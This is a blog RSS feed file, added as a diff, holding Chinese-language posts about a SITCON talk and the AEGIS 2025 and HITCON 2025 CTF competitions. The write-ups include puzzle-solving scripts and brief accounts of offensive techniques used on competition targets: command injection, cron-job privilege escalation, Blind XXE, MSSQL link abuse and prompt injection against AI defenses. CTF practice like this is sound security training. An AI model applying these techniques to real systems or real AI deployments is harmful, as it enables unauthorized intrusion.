@@ -1,0 +1,2172 @@
+<?xml version="1.0" encoding="UTF-8"?><rss version="2.0" xmlns:content="http://purl.org/rss/1.0/modules/content/"><channel><title>Flydragon&apos;s Blog</title><description>Myblog</description><link>https://flydragonw.github.io/</link><language>en</language><item><title>SITCON 2026 講者心得</title><link>https://flydragonw.github.io/posts/sitcon_2026/</link><guid isPermaLink="true">https://flydragonw.github.io/posts/sitcon_2026/</guid><description>投稿 SITCON 和成為尊貴的 R0 講者的心得</description><pubDate>Tue, 31 Mar 2026 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;&lt;img src=&quot;https://visitor-badge.laobi.icu/badge?page_id=flydragon.blog.sitcon_2026&amp;amp;left_color=%232b3645&amp;amp;right_color=%2364a2e8&quot; alt=&quot;visitor badge&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;前言&lt;/h2&gt;
+&lt;p&gt;最近投稿了 SITCON 2026，主題是《&lt;a href=&quot;https://sitcon.org/2026/agenda/2f85f0/&quot;&gt;一封 Email 盜走全校帳號：從 N-day 開始的漏洞研究&lt;/a&gt;》&lt;br /&gt;
+很幸運錄取了，並且被排在中研院人文館最大的 R0 演講廳&lt;br /&gt;
+這篇會分享一些我的心路歷程與 murmur，好奇議程內容的話可以等影片釋出&lt;/p&gt;
+&lt;p&gt;:::warning&lt;br /&gt;
+我的文筆很差，先拉個警告線，現在退出還來得及。&lt;br /&gt;
+:::&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;好想投 SITCON&lt;/h2&gt;
+&lt;p&gt;第一次聽到 SITCON 是在 2022 年，看到 Koying 和 Colten 在宣傳他們的&lt;a href=&quot;https://sitcon.org/2022/agenda/9109ae&quot;&gt;合作議程&lt;/a&gt;，但對他們的議程印象其實不深，畢竟他們對我來說已經是神一般的存在了。&lt;/p&gt;
+&lt;p&gt;總之因為這件事就回去翻了 2021 年的議程，不翻還好，一翻嚇一跳&lt;br /&gt;
+&lt;a href=&quot;https://sitcon.org/2021/agenda/97b49c22-89b5-4c66-94d4-108b36db0c19&quot;&gt;TwinkleStar03&lt;/a&gt; 和 &lt;a href=&quot;https://sitcon.org/2021/agenda/bb826e6d-8544-4101-8811-13032bd9a4fd&quot;&gt;Splitline&lt;/a&gt; 的議程直接震驚我三百年&lt;br /&gt;
+原來資訊領域還能有這麼有趣的一面，也從那天開始決定總有一天要投 SITCON&lt;/p&gt;
+&lt;p&gt;後來直到上大學都沒甚麼值得投稿的題材，做遊戲的故事也想用不同的載體分享&lt;br /&gt;
+就一直沒有投稿，直到 2025 HITCON CTF 決賽遇到 Denny 來擺攤，從賽中到晚宴都強烈推坑我投稿，才開始找適合分享的題材&lt;/p&gt;
+&lt;p&gt;總之最後就是在截稿死線超時 30 秒的時候完成投稿&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-1.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;噫！好！我中了！&lt;/h2&gt;
+&lt;p&gt;投稿上了之後就是做簡報與試講&lt;br /&gt;
+我總共試講了五次，每次都會刪改一大堆&lt;br /&gt;
+上台前 10 小時都沒有再修改簡報，應該算是準備充足的體現&lt;/p&gt;
+&lt;p&gt;因為很多認識的人都有投稿過 SITCON，我都狂看他們的議程錄影&lt;br /&gt;
+其中 &lt;a href=&quot;https://sitcon.org/2025/agenda/ca412a/&quot;&gt;ShallowFeather&lt;/a&gt; 學長完全是我的焦慮來源，因為他的議程大爆滿，整個演講廳都沒位置坐&lt;br /&gt;
+看完之後那幾天睡覺都會做惡夢，夢到沒人來聽我的議程&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-2.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;上台那個&lt;/h2&gt;
+&lt;p&gt;議程開始前 10 分鐘要報到，可以坐在講者預備席&lt;br /&gt;
+這邊會做一個靈魂拷問，問你麥克風要用戴的還是手持的&lt;br /&gt;
+我是完全不知道差在哪，所以學前一個講者選戴的&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-3.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;台上視角是這樣，如圖所見，講者視角看出去座位超空的&lt;br /&gt;
+在議程開始之前就破防了，沒人來聽的惡夢成真💀&lt;br /&gt;
+整場議程完全不敢抬頭看，要是看到一樣沒人的話感覺會在台上哭出來&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-4.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;議程整體來說蠻順利的，除了講到一半跳出來的 Discord 訊息&lt;/p&gt;
+&lt;p&gt;在上台之前我做了兩個檢查：&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;把音量調到 0（靜音）&lt;/li&gt;
+&lt;li&gt;開啟 Windows 的請勿打擾模式&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;而我沒意識到這兩個事實：&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;上台換音訊輸出的時候靜音會被自動解除&lt;/li&gt;
+&lt;li&gt;請勿打擾擋不住 Discord 的通知&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;這邊實名公審當時傳訊息給我的三個壞朋友，並向導播組致上最高的歉意&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-5.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;我自己也是很喜歡在 slido 留幹話的白目聽眾，精選幾個與眾分&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-6.png&quot; alt=&quot;alt text&quot; /&gt;
+&lt;img src=&quot;image-7.png&quot; alt=&quot;alt text&quot; /&gt;
+&lt;img src=&quot;image-8.png&quot; alt=&quot;alt text&quot; /&gt;
+&lt;img src=&quot;image-9.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;翻滾退場&lt;/h2&gt;
+&lt;p&gt;下台之後收到各個角度的圖片，發現從後面看的話人很多&lt;br /&gt;
+甚至沒位置坐只能用站的，不知道二樓有沒有滿&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-12.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;當講者的小福利除了保底午餐以及有免費衣服之外，還可以吃慶功宴&lt;br /&gt;
+又要到飯了！&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-13.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;賦歸&lt;/h2&gt;
+&lt;p&gt;SITCON 結束後的 48 小時之內我都是高強度自搜模式&lt;br /&gt;
+瘋狂海巡有沒有相關的貼文，這邊直接貼出我跟朋友們看到的貼文&lt;br /&gt;
+勸大家在網路上謹言慎行😔🫵&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-14.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-15.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-16.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-17.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-18.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-19.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-20.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-21.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;後記&lt;/h2&gt;
+&lt;p&gt;謝謝所有來聽的會眾，希望你們喜歡我的議程&lt;/p&gt;
+</content:encoded></item><item><title>AEGIS 神盾盃 2025 Qual/Final Write-up 與心得</title><link>https://flydragonw.github.io/posts/aegis_2025/</link><guid isPermaLink="true">https://flydragonw.github.io/posts/aegis_2025/</guid><description>和 Cake 參加神盾盃拿到第二名的 Write-up 與心得</description><pubDate>Sun, 28 Dec 2025 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;&lt;img src=&quot;https://visitor-badge.laobi.icu/badge?page_id=flydragon.blog.aegis_2025&amp;amp;left_color=%232b3645&amp;amp;right_color=%2364a2e8&quot; alt=&quot;visitor badge&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;前言&lt;/h2&gt;
+&lt;p&gt;神盾盃是台灣除了技能競賽以外獎金最高的比賽，但限制大學以上才能參加&lt;br /&gt;
+這次跟 CakeisTheFake 的好夥伴們一起參加，初賽第三名以及決賽第二名&lt;/p&gt;
+&lt;p&gt;共拿到 90200 元獎金，賺爛了賺爛了&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-1.png&quot; alt=&quot;image-1.png&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;神盾盃初賽&lt;/h2&gt;
+&lt;p&gt;前十名可以進入決賽，進入決賽就保底三萬元獎金&lt;br /&gt;
+所以如果是為了錢打比賽的話可以單刷進決賽，這樣會拿到最多錢&lt;/p&gt;
+&lt;h3&gt;gochal&lt;/h3&gt;
+&lt;p&gt;就是一個 XOR flag checker，只是用 golang 寫
+&lt;img src=&quot;image-2.png&quot; alt=&quot;image-2.png&quot; /&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;import base64
+
+b64 = &quot;W257U3hHXURjfERORUlOdUBZRUJSRV9Uc1hjfUpRfwpB&quot;
+key = (0x1A, 0x2B, 0x3C)
+
+data = base64.b64decode(b64)
+flag = bytes(b ^ key[i % 3] for i, b in enumerate(data)).decode(&quot;utf-8&quot;)
+print(flag)
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;call back&lt;/h3&gt;
+&lt;p&gt;追一下可以發現邏輯寫在 &lt;code&gt;sub_7FF7679F11C0&lt;/code&gt;
+這邊會讀 flag.txt 然後會跳到寫在 data 段的 shell code
+&lt;img src=&quot;image-3.png&quot; alt=&quot;image-3.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;看後面的訊息可以猜這題也是 flag checker
+&lt;img src=&quot;image-4.png&quot; alt=&quot;image-4.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;飛去 &lt;code&gt;unk_7FF7679F5040&lt;/code&gt;，make function，可以確認就是 flag checker
+&lt;img src=&quot;image-5.png&quot; alt=&quot;image-5.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;後面就是老生常談了&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;TARGET = &quot;8A167732F632676EF2FE0B42DC066342D856895CC6FC5B5AEA582360D27C3962E62A2F14D80C2342C8F41F6E&quot;
+K = 0x0094E590
+
+t = bytes.fromhex(TARGET)
+arr = bytearray()
+for i in range(0, 44, 4):
+    T = int.from_bytes(t[i:i+4], &quot;big&quot;)
+    U = ((T - 0x14) &amp;amp; 0xFFFFFFFF) ^ K
+    arr += ((U &amp;gt;&amp;gt; 1) &amp;amp; 0xFFFFFFFF).to_bytes(4, &quot;big&quot;)
+
+orig = bytearray(44)
+for i in range(0, 44, 2):
+    orig[i], orig[i+1] = arr[i+1], arr[i]
+
+print(bytes(orig))
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;NestingZip&lt;/h3&gt;
+&lt;p&gt;給了一個嵌套超多層的 zip 檔，可以寫個腳本解出最後的檔案&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;import os
+import zipfile
+import shutil
+
+def recursive_unzip(zip_path):
+    zip_path = os.path.abspath(zip_path)
+
+    while True:
+        extract_dir = os.path.splitext(zip_path)[0]
+        with zipfile.ZipFile(zip_path, &quot;r&quot;) as zf:
+            zf.extractall(extract_dir)
+
+        entries = os.listdir(extract_dir)
+        if len(entries) == 1:
+            candidate = os.path.join(extract_dir, entries[0])
+            if zipfile.is_zipfile(candidate):
+                print(f&quot;\rzip: {candidate}&quot;, end=&quot;&quot;)
+                shutil.move(candidate, zip_path)
+                shutil.rmtree(extract_dir)
+                continue
+        break
+
+
+if __name__ == &quot;__main__&quot;:
+    recursive_unzip(&quot;Nesting.zip&quot;)
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;解完之後可以拿到這個 &lt;code&gt;NOTflag.txt&lt;/code&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;vrq4tqyEs8zIoJLMoIvMk5Oghs+KoJ6gjMycjZrIoLyGncyNvJfMmaDOjKCeoMbPz5ugyJfOkcaC
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;base64 decode 出來是亂碼，傻住了十分鐘，看檔名才猜到要再做一次 NOT&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-6.png&quot; alt=&quot;image-6.png&quot; /&gt;&lt;/p&gt;
+&lt;h3&gt;m - rsa&lt;/h3&gt;
+&lt;p&gt;chatGPT 解掉了，好爽 ㄏㄏ&lt;/p&gt;
+&lt;blockquote&gt;
+&lt;p&gt;思路（簡述）&lt;br /&gt;
+1. 伺服器有一個固定的 3×3 矩陣 A，中心是未知 m，外圈 8 個素數會印出（或印出矩陣 A，中心不是數字）。&lt;br /&gt;
+2. 每次輸入 &apos;y&apos; 會給一組新的 RSA n 與 c = A^19 (mod n)。&lt;br /&gt;
+3. 因為 det(A^19) = det(A)^19，且 det(A) 對 m 呈線性（沿中心元素展開），&lt;br /&gt;
+所以蒐集多組 det(c) (mod n) 用 CRT 還原 det(A^19) 的整數值，取整數 19 次方根得到 det(A)；&lt;br /&gt;
+接著 det(A) = K*m + B ⇒ m = (det(A) - B) // K。&lt;br /&gt;
+4. 最後把 m 轉回 bytes 看看是不是可讀字串。&lt;/p&gt;
+&lt;/blockquote&gt;
+&lt;h3&gt;cipher restraunt&lt;/h3&gt;
+&lt;p&gt;是一個 python exe，可以拆 pyc 還原邏輯，但沒用
+總之可以用不同方法拿到一堆圖片 (A~Z)
+&lt;img src=&quot;image-7.png&quot; alt=&quot;image-7.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;exiftool 看圖片 comment 照著提示用 steghide 解，可以集齊這些提示&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;I am Legendary Utensil, and I can transform ingredients into dishes.
+
+I want to eat the food that the chef made, but he gave me gold coins and asked me to buy the ingredients on the list. The list only says &quot;PRIME&quot;. What are these ingredients?
+
+The chef loves prime numbers, and he will use them as ingredient codes.
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;還有這張圖片&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-8.png&quot; alt=&quot;image-8.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;答案是要把 P R I M E 五張圖對應的質數（圖片 Title）相乘之後跟沒用到的那張圖片一起丟進 OpenPuff&lt;/p&gt;
+&lt;p&gt;到底誰想的到 = =&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-9.png&quot; alt=&quot;image-9.png&quot; /&gt;&lt;/p&gt;
+&lt;h3&gt;Result&lt;/h3&gt;
+&lt;p&gt;第三名，成功進決賽，好耶 去台南玩囉&lt;br /&gt;
+其他隊友的初賽 write-up:&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;Whale &lt;a href=&quot;https://blog.whale-tw.com/2025/09/28/aegis-2025/&quot;&gt;神盾盃 2025 Qual Writeup - by Whale120&lt;/a&gt;&lt;/li&gt;
+&lt;li&gt;Naup &lt;a href=&quot;https://naup.mygo.tw/2025/10/24/2025-AEGIS-CTF-writeup/&quot;&gt;2025 神盾杯 Qual - writeup&lt;/a&gt;&lt;/li&gt;
+&lt;li&gt;rota1001 (還沒寫😡)&lt;/li&gt;
+&lt;li&gt;Aukro (還沒寫😡)&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;&lt;img src=&quot;image-10.png&quot; alt=&quot;image-10.png&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;神盾盃決賽&lt;/h2&gt;
+&lt;p&gt;進決賽的又是一堆老熟人，忘記誰提的絕妙點子：大家一起包棟民宿&lt;br /&gt;
+我剛好有 Agoda 白金會員，所以就幫忙訂，結果訂到一間離會場超遠的💀&lt;br /&gt;
+總之我們四隊的人就一起住，剛好還順便練習了 GCC 面試（決賽和面試撞期）&lt;br /&gt;
+&lt;img src=&quot;image-11.png&quot; alt=&quot;image-11.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;決賽的賽制是 霸主攻防+滲透&lt;br /&gt;
+霸主攻防就是 pwn / prompt injection，霸主可以上 patch / 下防禦 prompt&lt;br /&gt;
+主要算分是看滲透，霸主攻防影響的是額外獎金跟分數倍率&lt;/p&gt;
+&lt;h3&gt;Day 1&lt;/h3&gt;
+&lt;p&gt;發現沒帶 RJ45 轉接頭，只好 UberEat 送過來&lt;br /&gt;
+一條 600 的轉接頭，開局直接 -600&lt;br /&gt;
+甚至不是馬上送，送到都已經下午了 = =&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-12.png&quot; alt=&quot;image-12.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;直接被硬控半天，只能去看 pwn，幸好第一天的 pwn 都是常見的洞&lt;br /&gt;
+寫了一個 cmdi 的 exploit 之後就只負責把哪裡有洞整理成 List 丟給隊裡的 pwnGPT，拿到網路線之前真的太坐牢了，debug 還要跑去看隊友電腦&lt;/p&gt;
+&lt;p&gt;（沒內網，跟 pwnGPT 對話 辛酸畫面流出）
+&lt;img src=&quot;image-13.png&quot; alt=&quot;image-13.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;這個 cmdi 爽到 12:30 左右就被 patch 掉了&lt;br /&gt;
+後面就是一直 exploit -&amp;gt; patch&lt;/p&gt;
+&lt;p&gt;只好一直吃小點心，又要到飯了
+&lt;img src=&quot;image-14.png&quot; alt=&quot;image-14.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;prompt injection 拿了之前收集的 prompt 去戳都失敗了&lt;br /&gt;
+但幸好只 delay 1 回合，等有人成功再抄作業就好了&lt;/p&gt;
+&lt;p&gt;終於拿到網路線之後去看滲透，接手的時候鯨魚已經 access 兩台 warmup 獨立靶機，但其中一台不知道怎麼提權
+&lt;img src=&quot;image-15.png&quot; alt=&quot;image-15.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;上去翻垃圾很久都沒想法，後來想說再看一下 LINPEAS 好了&lt;br /&gt;
+然後就看到一個 root cronjob，然後檔案可寫 超ㄏ&lt;/p&gt;
+&lt;p&gt;總之快樂提權、把那台上的 flag 都撈一撈之後 Day 1 就差不多結束了&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-16.png&quot; alt=&quot;image-16.png&quot; /&gt;&lt;/p&gt;
+&lt;h3&gt;Day 2&lt;/h3&gt;
+&lt;p&gt;第二天都在跟鯨魚打 AD Set，因為 AI 達人 Aukro 把 AI 題拿捏了&lt;br /&gt;
+Initial Access 要打 Blind XXE，我是一點想法都沒有🤡&lt;br /&gt;
+幸好台大林同學很強，我還在點心區做奶精奶茶的時候他就打進去了&lt;/p&gt;
+&lt;p&gt;翻這台 WEB01 可以拿到連 DB01 的 credential，然後 DB01 可以 link 到 DB02&lt;br /&gt;
+目前為止就有好幾把 flag 能拿了，帥帥帥&lt;/p&gt;
+&lt;p&gt;但沒出意外的話就要出意外了，開始卡關&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;WEB01 提權完了，在 DMZ 外面摸不到其他台&lt;/li&gt;
+&lt;li&gt;DB01 找不到提權路徑&lt;/li&gt;
+&lt;li&gt;DB02 找不到提權路徑&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;只好忍痛開錦囊（有 quota 可以問主辦單位拿提示）&lt;br /&gt;
+原來是 DB01 link 到 DB02 還可以再 link 回來，此時就是 DB01 sa 了&lt;/p&gt;
+&lt;p&gt;此時我就滑壘中離了，因為忘記要面試 GCC ㄏㄏ&lt;br /&gt;
+城市老鼠般躲到旁邊的樓梯間偷偷面試，問題是樓梯間用了感應燈&lt;br /&gt;
+自我介紹的時候燈一直暗掉，我又沒有開視訊鏡頭，面試老師那邊聽起來就是我一直卡詞講不好，但其實是因為眼前一片黑我在邊嘗試開燈邊講&lt;br /&gt;
+無助的像是剛出生的小鹿一樣，最後也理所當然地沒錄取😭賠了夫人又要當一年兵&lt;/p&gt;
+&lt;p&gt;面試結束，回來之後還是沒啥想法，一直困在瀏覽器紀錄的 rabbit hole，鯨魚也把該拿的 flag 都拿完了（很多）&lt;br /&gt;
+後來我就回 WEB01 繼續翻垃圾，發現有個 IDOR 的 flag 漏拿了&lt;br /&gt;
+體驗了一把垃圾堆裡撿到錢的快感&lt;/p&gt;
+&lt;p&gt;我們的垂死掙扎就是不停開錦囊，但都沒甚麼用了&lt;br /&gt;
+止步於 DB02，拿不到 shell QQ&lt;/p&gt;
+&lt;p&gt;後來問了隔壁牛肉湯，說是用祖國人寫的工具可以掃到 DB02 的 sa 弱密碼，牛逼666&lt;/p&gt;
+&lt;p&gt;結束之前麒升學長還打了一個沒人打的 pwn 帥帥帥（然後就被 patch 掉了，霸主不講武德）&lt;br /&gt;
+幸好最後我們是第二名，耶
+&lt;img src=&quot;image-17.png&quot; alt=&quot;image-17.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;其他隊友的決賽 write-up:&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;Whale &lt;a href=&quot;https://blog.whale-tw.com/2025/11/24/god-shield-final-2025/&quot;&gt;神盾盃 2025 Qual Writeup - by Whale120&lt;/a&gt;&lt;/li&gt;
+&lt;li&gt;Naup (還沒寫😡)&lt;/li&gt;
+&lt;li&gt;rota1001 &lt;a href=&quot;https://hackmd.io/@rota1001/aegis2025&quot;&gt;神盾盃 2025 write-up&lt;/a&gt;&lt;/li&gt;
+&lt;li&gt;Aukro (還沒寫😡)&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h2&gt;後記&lt;/h2&gt;
+&lt;p&gt;今年神盾是我參加過覺得題目品質最優的決賽&lt;br /&gt;
+有趣又能學到東西，難度也不會過高&lt;br /&gt;
+不過收穫最大的是從隔壁組聽到 DCSync 的笑話，真的超好笑&lt;/p&gt;
+&lt;blockquote&gt;
+&lt;p&gt;DCSync = Discord Sync&lt;/p&gt;
+&lt;/blockquote&gt;
+&lt;p&gt;隔壁組都是綠色勾勾的紅紅實習生跟打 pwn2own 拿過幾萬美金的大駭客&lt;br /&gt;
+反觀我們這組都是乖寶寶好學生，我覺得輸的不冤😤&lt;br /&gt;
+（反串要註明）&lt;/p&gt;
+&lt;p&gt;離開台南之前我們吃了炸串吃到飽當慶功宴，耶
+&lt;img src=&quot;image-18.png&quot; alt=&quot;image-18.png&quot; /&gt;&lt;/p&gt;
+</content:encoded></item><item><title>HITCON CTF 2025 Qual/Final Write-up 與心得</title><link>https://flydragonw.github.io/posts/hitconctf_2025/</link><guid isPermaLink="true">https://flydragonw.github.io/posts/hitconctf_2025/</guid><description>和竹狐參加 HITCON CTF 拿到第一名和擔任 HITCON Cyber Range staff 的心得</description><pubDate>Sat, 27 Dec 2025 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;&lt;img src=&quot;https://visitor-badge.laobi.icu/badge?page_id=flydragon.blog.hitcon_2025&amp;amp;left_color=%232b3645&amp;amp;right_color=%2364a2e8&quot; alt=&quot;visitor badge&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;前言&lt;/h2&gt;
+&lt;p&gt;今年剛好同時參加了 Cyber Range 和 CTF，而且拿了第一名，這種經驗應該蠻少見的，所以決定紀錄一下。&lt;/p&gt;
+&lt;p&gt;&lt;a href=&quot;https://www.facebook.com/HITCON/posts/hitcon-ctf-%E6%B1%BA%E8%B3%BD%E5%8F%83%E6%88%B0%E9%9A%8A%E4%BC%8D%E4%BB%8B%E7%B4%B9-part-iii%E4%BB%8A%E5%A4%A9%E6%98%AF%E6%9C%80%E5%BE%8C%E4%B8%80%E6%B3%A2%E7%9A%84%E6%B1%BA%E8%B3%BD%E9%9A%8A%E4%BC%8D%E4%BB%8B%E7%B4%B9%E5%9B%89%E9%99%A4%E4%BA%86%E5%BE%9E%E5%88%9D%E8%B3%BD%E9%A0%86%E5%88%A9%E6%99%89%E7%B4%9A%E7%9A%84%E9%9A%8A%E4%BC%8D%E4%B9%8B%E5%A4%96%E9%82%84%E5%8C%85%E5%90%AB%E4%BA%86%E5%88%9D%E8%B3%BD%E7%9A%84%E5%8F%B0%E7%81%A3%E7%AC%AC%E4%B8%80%E5%90%8D%E9%9A%8A%E4%BC%8D%E4%BB%A5%E5%8F%8A%E4%B8%80%E6%94%AF%E9%82%80%E8%AB%8B%E9%9A%8A%E4%BC%8D%E5%92%8C/968027312032565/&quot;&gt;星爆牛炒竹狐&lt;/a&gt;拆隊了，正常來說遇到這種情況我會跟 Cake 好朋友們一起打，但因為各種 Drama 我們也拆隊了。最後攜家帶眷加入&lt;a href=&quot;https://bamboofox.org/&quot;&gt;竹狐&lt;/a&gt;，感謝 &lt;a href=&quot;https://blog.ching367436.me/&quot;&gt;Ching&lt;/a&gt; 和竹狐的大家願意收留我們 &amp;gt;&amp;lt;&lt;/p&gt;
+&lt;p&gt;不過我的拖延症太嚴重，這篇拖很久才寫，題目細節都忘了很多，就紀錄我印象比較深的題目，拍謝&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-1.png&quot; alt=&quot;image-1.png&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;HITCON CTF 初賽&lt;/h2&gt;
+&lt;p&gt;應該是公認目前台灣難度最高的 CTF 比賽&lt;br /&gt;
+而今年初賽的前四名台灣隊伍可以進入實體交流賽（類決賽）&lt;/p&gt;
+&lt;h4&gt;vibe2&lt;/h4&gt;
+&lt;p&gt;是一個會用 matplot 畫圖的程式，流程簡單來說如下&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;生成一組隨機的 secret_phrase 字串&lt;/li&gt;
+&lt;li&gt;這個字串可以用 ASCII bytes 表示，再用 matplot 把這個 list 印出來&lt;/li&gt;
+&lt;li&gt;五分鐘之內把圖還原成 secret_phrase 就能拿到 flag&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;但因為這個圖的畫法還蠻複雜的，點之間可以互相影響畫法，沒辦法一個點一個點爆破，但去逆向畫法更不現實，所以我往設置 constraint 降低爆破難度的方向去想&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;不斷重新抽圖直到 secret_phrace 中同時出現 &lt;code&gt;!&lt;/code&gt; 和 &lt;code&gt;z&lt;/code&gt;（透過圖高度是否最高判斷）&lt;/li&gt;
+&lt;li&gt;爆破三個點直到 match 這一小段的 target&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;刷首抽成功的機率是 32% (by ChatGPT)，聽起來蠻 feasible 的
+但這樣會 TLE 😭
+&lt;img src=&quot;image-2.png&quot; alt=&quot;image-2.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;轉個念想想覺得五分鐘其實滿多的，感覺可以刷完首抽之後手動拉圖&lt;br /&gt;
+所以就 vibe coding 了一個 GUI 拉圖工具&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-3.png&quot; alt=&quot;image-3.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;在我眼睛瞎掉/拉圖成功之前 &lt;a href=&quot;https://unichk.github.io/&quot;&gt;unicorn&lt;/a&gt; 就把這題解掉了，真的好強...&lt;br /&gt;
+大概就是假設 secret_phrace 的結尾是 &lt;code&gt;z!&lt;/code&gt; 然後爆破其他位子看圖有沒有變更像&lt;/p&gt;
+&lt;h4&gt;huge-hashtable&lt;/h4&gt;
+&lt;p&gt;這題是筆記管理系統，有一個自己實作的 hash，有以下功能&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;註冊/登入/登出&lt;/li&gt;
+&lt;li&gt;創建/讀取筆記&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;&lt;img src=&quot;image-4.png&quot; alt=&quot;image-4.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;那個時候我的想法是直接爆，大力出奇蹟（好傻好天真）&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-5.png&quot; alt=&quot;image-5.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;但這個時間複雜度直接炸裂，失敗之後就都沒往碰撞的方向想，最後沒解出來QQ&lt;/p&gt;
+&lt;p&gt;後來看到 HITCON Discord 有人分享解法，是找 &lt;code&gt;hash(&quot;note-{owner}-{title}&lt;/code&gt; 跟 &lt;code&gt;hash(&quot;user-{username};&quot;)&lt;/code&gt; 的碰撞（birthday attack）做出 heap leak 再用任意讀拿 flag&lt;/p&gt;
+&lt;p&gt;我記得這題當初不是標 pwn，騙我 😭&lt;/p&gt;
+&lt;h4&gt;simple-drive &amp;amp; simple-drive2&lt;/h4&gt;
+&lt;p&gt;被其他題目痛擊之後四處逛其他隊友解到一半的題目&lt;br /&gt;
+這題是一個雲端 drive，我看到的時候 &lt;a href=&quot;https://naup.mygo.tw/&quot;&gt;Naup&lt;/a&gt; 跟 &lt;a href=&quot;https://asia-hokak.github.io/&quot;&gt;Dr.Dog&lt;/a&gt; 已經把解法想出來了，甚至腳本都寫得差不多了&lt;br /&gt;
+但語音聽起來他們有點 struggle，找不到腳本錯在哪，所以我就去把腳本寫出來撿頭了
+抱歉ㄏㄏ
